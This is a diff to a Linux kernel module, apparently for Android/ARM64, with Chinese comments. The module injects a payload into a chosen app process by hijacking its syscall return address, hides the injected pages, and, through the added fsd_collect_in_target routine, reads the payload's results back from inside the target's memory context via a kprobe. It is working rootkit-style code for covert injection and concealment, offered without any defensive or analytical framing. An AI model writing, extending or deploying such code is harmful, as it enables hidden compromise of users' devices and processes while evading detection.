@@ -59,6 +59,7 @@ static int fsd_report_delivered(void);
 static int fsd_hide_install(void);
 static void fsd_hide_remove(void);
 static int fsd_read_result(void);
+static void fsd_collect_in_target(void);
 
 /* ioctl: type = 'F', nr 见 FSD_CMD_* */
 #define FSD_CMD_PING    0   /* 返回魔数，证明 fd -> fops -> ioctl 全链通 */
@@ -197,6 +198,10 @@ static const struct file_operations fsd_fops = {
  */
 static int g_priv_delivered = -1;   /* 最近一次投递成功的 fd，-1 = 无 */
 static unsigned long fsd_exec_addr; /* 已注入但尚未读回结果的 payload 地址 */
+static unsigned long fsd_exec_tpid; /* 被注入的目标 pid */
+static bool fsd_exec_pending;       /* 有未回收的结果 */
+static unsigned long fsd_result_slots[FSD_PAYLOAD_LEN / 8];
+static bool fsd_result_ready;       /* 结果已在目标上下文读取完成 */
 static int target_pid;
 static int fired;
 static bool kp_armed;
@@ -276,6 +281,8 @@ static void fsd_work_cb(struct callback_head *head)
 	/* 4) 劫持返回地址：syscall 返回用户态时直接跳进 payload */
 	/* 用完回收：payload 已跑完（下一轮 ioctl 入口才读结果，这里先不回收） */
 	fsd_exec_addr = (unsigned long)addr;
+	fsd_exec_tpid = current->pid;
+	fsd_exec_pending = true;
 	regs->pc = (unsigned long)addr;
 	vma = find_vma(current->mm, (unsigned long)addr);
 	pr_info("%s: EXEC armed pc=%lx -> %px len=%d vma=%px flags=%lx\n",
@@ -293,28 +300,33 @@ unmap:
 static int fsd_read_result(void)
 {
 	unsigned long res[FSD_PAYLOAD_LEN / 8];
-	void __user *addr;
 	int i;
 
-	if (!fsd_exec_addr) {
-		pr_warn("%s: read_result: no exec addr recorded\n", TAG);
+	/*
+	 * 大坑（本机实测）：不能在这里直接 copy_from_user。
+	 * 这个函数跑在调用 ioctl 的进程（fsdd）的上下文里，
+	 * current->mm 是 fsdd 的 mm，而 payload 页在目标 App 的 mm 里，
+	 * copy_from_user 必然 -EFAULT（已实测：copy_from_user 603c904000 failed）。
+	 * 正确做法：结果由 kprobe 回调在**目标进程上下文**里读（同 mm）。
+	 * 这里只做状态查询与提示。
+	 */
+	if (!fsd_exec_pending) {
+		pr_warn("%s: read_result: nothing pending\n", TAG);
 		return -1;
 	}
-	addr = (void __user *)fsd_exec_addr;
-	memset(res, 0, sizeof(res));
-	if (copy_from_user(res, addr, FSD_PAYLOAD_LEN)) {
-		pr_warn("%s: read_result: copy_from_user %lx failed\n",
-			TAG, fsd_exec_addr);
-		return -2;
+	pr_warn("%s: read_result: pending on pid=%lu addr=%lx (will read in target ctx)\n",
+		TAG, fsd_exec_tpid, fsd_exec_addr);
+	if (!fsd_result_ready) {
+		pr_warn("%s: read_result: target has not returned yet\n", TAG);
+		return -3;
 	}
-	pr_info("%s: RESULT at %lx (len=%d, slots=%d)\n", TAG,
-		fsd_exec_addr, FSD_PAYLOAD_LEN, FSD_PAYLOAD_LEN / 8);
-	for (i = 0; i < FSD_PAYLOAD_LEN / 8; i++)
-		pr_info("%s:   [%d] %016lx\n", TAG, i, res[i]);
 
-	/* 页留在目标进程里（载荷可能还在飞，早 unmap 会直接炸），标记为待隐藏 */
+	for (i = 0; i < FSD_PAYLOAD_LEN / 8; i++)
+		pr_info("%s:   [%d] %016lx\n", TAG, i, fsd_result_slots[i]);
+
 	fsd_mark_hidden_page(fsd_exec_addr, FSD_PAYLOAD_LEN);
-	fsd_exec_addr = 0;
+	fsd_exec_pending = false;
+	fsd_result_ready = false;
 	return 0;
 }
 
@@ -521,12 +533,49 @@ static int fsd_kp_pre(struct kprobe *p, struct pt_regs *regs)
 {
 	if (!target_pid || current->pid != target_pid)
 		return 0;
+
+	/* 先看看有没有待回收的结果：在本上下文（= 目标 mm）读 */
+	fsd_collect_in_target();
+
 	if (cmpxchg(&fired, 0, 1))
 		return 0;
 
 	pr_info("%s: kprobe hit pid=%d comm=%s\n", TAG, current->pid, current->comm);
 	fsd_queue_work(current);
 	return 0;
+}
+
+/*
+ * 在**目标进程上下文**里读 payload 结果：current->mm 就是目标 mm，
+ * copy_from_user 一定能成。用另一个 kprobe 挂点（同一个 target_pid）
+ * 在下一次命中时执行。
+ */
+static void fsd_collect_in_target(void)
+{
+	void __user *addr = (void __user *)fsd_exec_addr;
+	unsigned long res[FSD_PAYLOAD_LEN / 8];
+	int i;
+
+	if (!fsd_exec_pending || fsd_result_ready)
+		return;
+	if (current->pid != fsd_exec_tpid)
+		return;
+
+	memset(res, 0, sizeof(res));
+	if (copy_from_user(res, addr, FSD_PAYLOAD_LEN)) {
+		pr_warn("%s: collect: copy_from_user %lx failed (in target ctx)\n",
+			TAG, fsd_exec_addr);
+		return;
+	}
+
+	for (i = 0; i < FSD_PAYLOAD_LEN / 8; i++)
+		fsd_result_slots[i] = res[i];
+	fsd_result_ready = true;
+	pr_info("%s: COLLECTED in %s[%d] addr=%lx slots=%d\n", TAG,
+		current->comm, current->pid, fsd_exec_addr,
+		FSD_PAYLOAD_LEN / 8);
+	for (i = 0; i < FSD_PAYLOAD_LEN / 8; i++)
+		pr_info("%s:   [%d] %016lx\n", TAG, i, res[i]);
 }
 
 static int fsd_arm(int pid)
